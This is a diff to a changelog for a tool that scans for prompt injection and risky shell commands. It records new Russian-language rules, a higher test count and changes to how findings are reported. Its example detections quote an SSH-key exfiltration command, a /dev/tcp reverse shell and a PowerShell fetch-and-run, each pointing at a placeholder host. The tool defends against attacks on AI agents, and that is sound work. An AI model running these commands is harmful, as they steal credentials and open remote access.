@@ -10,7 +10,7 @@ Action. Work by 0xFrPr adds Russian, seven more ways to hide wording, and attack
 split over several messages. The new `pi-command` says what a shell command would do
 before you approve it. The August study has a
 [correction](RESULTS.md#14-correction-after-publication-2026-12-29).
-671 → 1000 tests. 18 prompt scanner rules and 16 skill linter rules, as before. Six
+671 → 1001 tests. 18 prompt scanner rules and 16 skill linter rules, as before. Six
 new IDs for Russian wording, `PI-RU-*`, stand next to the six Arabic ones.
 
 ### Corrections of 2026-12-30 and 2026-12-31
@@ -53,8 +53,10 @@ the whole address.
   100,000 characters. A report says when something is missing.
 - A finding shows every program that it is about, up to ten. It used to show the first
   one, so a second address could be missing. When it takes two programs to see the
-  reason, as in `tar czf a.tgz ~/.ssh && curl -T a.tgz ADDRESS`, both are shown. New in
-  the JSON output: `also`, `left_out`, `shortened` and `reason_shown`.
+  reason, as in `tar czf a.tgz ~/.ssh && curl -T a.tgz ADDRESS`, both are shown. When it
+  stands around a program, as in `bash -c 'exec bash -i &>/dev/tcp/HOST/4444'`, the
+  command around it is shown as well. New in the JSON output: `also`, `left_out`,
+  `shortened` and `reason_shown`.
 - An open rule shows the program that it is about. For PowerShell, a report shows
   `iex (iwr ADDRESS)` as a whole, and no longer only `iex`.
   `scripts/measure_commands.py --show` prints the same texts as a report.
